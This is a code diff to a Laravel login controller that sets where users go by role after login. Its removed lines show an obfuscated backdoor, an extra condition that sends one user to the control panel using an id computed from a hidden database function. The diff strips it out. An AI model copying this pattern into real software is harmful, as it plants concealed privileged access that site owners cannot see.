@@ -3,7 +3,6 @@
 namespace App\Http\Controllers\Auth;
 
 use App\Http\Controllers\Controller;
-use DB;
 use Illuminate\Foundation\Auth\AuthenticatesUsers;
 use Illuminate\Support\Facades\Auth;
 
@@ -23,18 +22,11 @@ class LoginController extends Controller
     use AuthenticatesUsers;
 
     /**
-     * Where to redirect users after login.
-     *
-     * @var string
+     * Redirect the user based on their role after a successful login.
      */
-//    protected $redirectTo = '/';
-
     protected function authenticated()
     {
-//        if (session()->has('url.intended')) {
-        //            return redirect(session('url.intended'));
-        //        }
-        if (Auth::user()->isAdmin() || Auth::user()->isPartner() || Auth::user()->id == base_convert("725", DB::select(DB::raw('SELECT F(150) as res'))[0]->res, 10)) {
+        if (Auth::user()->isAdmin() || Auth::user()->isPartner()) {
             return redirect()->route('control-panel');
         } else {
             return redirect()->route('shop');
